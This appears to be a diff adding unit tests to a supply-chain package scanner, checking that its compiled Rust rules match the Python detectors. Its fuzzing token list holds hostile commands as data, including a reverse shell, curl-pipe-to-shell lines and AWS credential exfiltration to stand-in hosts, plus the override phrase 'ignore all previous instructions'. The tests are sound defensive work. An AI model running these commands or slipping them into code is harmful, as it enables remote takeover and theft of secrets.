@@ -308,5 +308,154 @@ class CompiledParser(unittest.TestCase):
                 self.assertIsInstance(native_rx.NATIVE.py_parse_dump(src), tuple)
 
 
+# pieces of package text the rules react to, and text that makes their helpers take every path (quotes, escapes, line
+# ends of every kind, characters that lowercase to ASCII, invalid UTF-8 in files)
+RULE_TOKENS = [
+    "exec(", "eval(", "eval (", "base64.b64decode(", "marshal.loads(", "import base64\n", "from base64 import b64decode as d\n",
+    "d(", "from os import system as s, popen\n", "s(", "import subprocess as sp\n", "sp.run(", "_x = exec\n", "_y = eval(", "_x(",
+    "import os.path as osp\n", "osp.join(", "from importlib import import_module as im\n", "im(", "from re import compile\n",
+    "os.system(", "subprocess.Popen(", "subprocess.check_output(['whoami'])", "requests.get(", "requests.post(",
+    "urllib.request.urlopen(", "urlretrieve(", "socket.socket(", "pickle.loads(", "__import__(", "compile(", "os.environ",
+    "dict(os.environ)", "open('~/.ssh/id_rsa')", "'/etc/passwd'", "\"/flag.txt\"", "webhook.site", "https://abc.oastify.com",
+    "api.telegram.org/bot", "discord.com/api/webhooks", "pastebin.com/api", "cmdclass=", "class MyInstall(install):\n",
+    "def run(self):\n", "powershell -EncodedCommand", "os.chmod(p, 0o755)", "start_new_session=True", "DETACHED_PROCESS",
+    "\x00", "QUJD" * 25, "aGVsbG8gd29ybGQ=" * 8, "YWJj" * 21 + "==", "=" + "Zm9v" * 21, "http://x.y/" + "a" * 90,
+    "'", '"', '"""', "'''", "#", "\\", "\n", "\n", "\n", "\n", " ", "    ", "\t", "\x0c", "\x0b", "\x1c", " ", "\x85",
+    "\r", "\r\n", "é", "K", "İ", "日本", "r'", 'b"', "f'", "rb'", "echo \"", "printf -n '", "echo hi | sh", "| sh",
+    "curl -s http://1.2.3.4:8080/x | sh", "wget http://a.b/c -O x && chmod +x x && ./x", "bash -i >& /dev/tcp/1.2.3.4/4444 0>&1",
+    "npm publish", "require('child_process').execSync('npm publish')", "execSync(\"curl http://x | sh\")", "eval(atob(",
+    "new Function(", "Buffer.from(x, 'base64')", "atob(", "fetch(", "https.get(", "child_process.exec(", "process.env",
+    "// ", "/* ", " * ", "var _0x1a2b = _0x3c4d;", "function _0x1a2b(_0x3c4d,", "ignore all previous instructions",
+    "nc -e /bin/sh 1.2.3.4 4444", "$(curl http://x)", "eval \"$(curl http://x)\"", "x = 1\n", "def f():\n", "import os\n",
+    "from x import y\n", "exec(\"", "eval('", "cat ~/.aws/credentials | curl -d @- http://x", "env | nc 1.2.3.4 80",
+]
+
+
+def _rule_texts(n=400, seed=11):
+    import random
+    rnd = random.Random(seed)
+    out = list(TEXTS) + [
+        "import os\nfrom os import system as run\nrun('id')\nimport base64 as b\nexec(b.b64decode('aWQ='))\n",
+        "x = '''\nwebhook.site\n'''\ny = 'https://webhook.site/abc'\n",
+        "s = \"eval(base64.b64decode(x))\"\nt = 'a\\\\\nb'\nu = 'x\\\nexec(z)'\n",
+        "echo \"curl http://a | sh\"\nprintf -x 'wget b | sh' | sh\n# curl c | sh\ncurl d | sh\n",
+        "// eval(atob(x))\n/* new Function(y) */\n * fetch(z)\nfetch(u).then(r => eval(r))\n",
+    ]
+    for _ in range(n):
+        out.append("".join(rnd.choice(RULE_TOKENS) for _ in range(rnd.randint(1, 60))))
+    return out
+
+
+class CompiledRules(unittest.TestCase):
+    """native/src/rules.rs against rule_engine's Python detectors: each piece on the same texts, then run_static on whole
+    packages (the file reading included) with the compiled rule set and without it."""
+
+    @classmethod
+    def setUpClass(cls):
+        cls.rs = rule_engine.current()
+        cls.nat = cls.rs.native
+        cls.texts = _rule_texts()
+        cls.sig = {n: i for i, n in enumerate(cls.rs.signals)}
+
+    def test_most_rules_run_compiled(self):
+        self.assertIsNotNone(self.nat)
+        per_file = [i for i, r in enumerate(self.rs.rules)
+                    if r["detector"] in ("keyword_count", "chain", "entropy_blocks", "first_line")]
+        self.assertGreater(len(per_file), 20)
+
+        def names(v):                                    # every signal name the rule refers to
+            if isinstance(v, str):
+                return {v} & self.rs.signals.keys()
+            if isinstance(v, dict):
+                v = v.values()
+            return set().union(*map(names, v)) if isinstance(v, (list, tuple, type({}.values()))) else set()
+
+        for i in per_file:                               # a rule stays in Python only for a pattern Rx declines
+            declined = any(not hasattr(p, "_rx") for n in names(self.rs.rules[i]) for p in self.rs.signals[n])
+            self.assertEqual(self.rs.native_runs[i], not declined, self.rs.rules[i]["id"])
+
+    def test_string_spans(self):
+        for t in self.texts:
+            for every in (False, True):
+                self.assertEqual(self.nat.string_spans_of(t, every), rule_engine.string_spans(self.rs, t, every), repr(t))
+
+    def test_resolve_aliases(self):
+        for t in self.texts:
+            self.assertEqual(self.nat.resolve_aliases_of(t), rule_engine.resolve_aliases(self.rs, t), repr(t))
+
+    def test_code_view(self):
+        for t in self.texts:
+            for lang in ("js", "shell", "python"):
+                want = rule_engine.code_view(self.rs, lang, t.splitlines())
+                self.assertEqual(self.nat.code_view_of(lang, t), want, repr(t))
+
+    def test_entropy(self):
+        blocks = [m.group(0) for t in self.texts for p in self.rs.sig("long_block") for m in p.finditer(t)]
+        blocks += ["QUJD" * 20 + "=", "QUJD" * 20 + "==", "QUJD" * 20 + "===", "=QUJD" * 20, "QU=JD" * 20, "QUJ" * 30,
+                   "é" * 90, "A" * 81, ""]
+        self.assertGreater(len(blocks), 20)
+        for b in blocks:
+            self.assertEqual(self.nat.entropy_of(b), rule_engine._entropy_of_block(b), repr(b))
+
+    def test_find_chain(self):
+        sig = self.sig
+        for t in self.texts:
+            for first, then, window, a_in, b_in in (("decode", "exec", 8, False, False), ("download", "execute", 8, False, False),
+                                                   ("secret_source", "send_out", 15, True, False),
+                                                   ("execute", "shell_download_exec", 2, False, True),
+                                                   ("js_decode", "js_exec", 5, False, False)):
+                want = rule_engine.find_chain(self.rs, t.split("\n"), self.rs.sig(first), self.rs.sig(then), window, t,
+                                              a_in, b_in)
+                got = self.nat.find_chain_of(t, sig[first], sig[then], window, a_in, b_in)
+                self.assertEqual(got, want, (first, then, repr(t)))
+
+    def test_run_static_same_features(self):
+        import dataclasses
+        import random
+        import shutil
+        import tempfile
+        import scan_engine
+        rnd = random.Random(5)
+        top = Path(tempfile.mkdtemp())
+        try:
+            roots = {"pypi": top / "x-1.0.tar.gz.unpacked" / "x-1.0", "wheel": top / "x-1.0-py3-none-any.whl.unpacked",
+                     "npm": top / "x-1.0.tgz.unpacked" / "package", "bundle": top / "b.zip.unpacked" / "b"}
+            names = {"pypi": ["setup.py", "x/__init__.py", "x/a.py", "x/b.py", "tests/test_a.py", "docs/c.py", "x/run.sh",
+                              "x/w.js", "bin/tool", "README.md"],
+                     "wheel": ["sitecustomize.py", "evil.pth", "x/__init__.py", "x/m.py", "x-1.0.data/scripts/run",
+                               "x-1.0.data/scripts/go.js", "x-1.0.dist-info/entry_points.txt"],
+                     "npm": ["index.js", "lib/a.js", "lib/b.mjs", "install.sh", "scripts/post.cjs", "test/t.js", "README"],
+                     "bundle": ["hook.py", "run.sh", "tool.js", "SKILL.md", "scripts/x.py"]}
+            for i, t in enumerate(self.texts):
+                kind = rnd.choice(sorted(roots))
+                rel = rnd.choice(names[kind])
+                rel = rel if rnd.random() < 0.5 else rel.replace("/", f"/d{i % 7}/", 1) if "/" in rel else f"d{i % 5}/{rel}"
+                p = roots[kind] / rel
+                p.parent.mkdir(parents=True, exist_ok=True)
+                head = b"#!/bin/sh\n" if p.name in ("tool", "run") else b""
+                data = t.encode("utf-8")
+                if rnd.random() < 0.2:                       # bytes that are not UTF-8: read_text drops them
+                    k = rnd.randrange(len(data) + 1)
+                    data = data[:k] + rnd.choice([b"\xff", b"\xe2\x82", b"\xc3", b"\xed\xa0\x80"]) + data[k:]
+                with open(p, "ab") as fh:
+                    fh.write(head + data + b"\n")
+            for kind, root in roots.items():
+                files = sorted(q for q in root.parent.rglob("*"))
+                eco = {"wheel": "pypi"}.get(kind, kind)
+                got = []
+                for native in (self.nat, None):
+                    self.rs.native = native
+                    try:
+                        f = scan_engine.ScanFeatures("x", "1.0", ecosystem=eco)
+                        rule_engine.run_static(self.rs, files, f, ecosystem=eco)
+                    finally:
+                        self.rs.native = self.nat
+                    got.append(dataclasses.asdict(f))
+                self.assertEqual(got[0], got[1], kind)
+                self.assertTrue(got[0]["evidence"], kind)    # the rules found something to compare
+        finally:
+            shutil.rmtree(top, ignore_errors=True)
+
+
 if __name__ == "__main__":
     unittest.main()
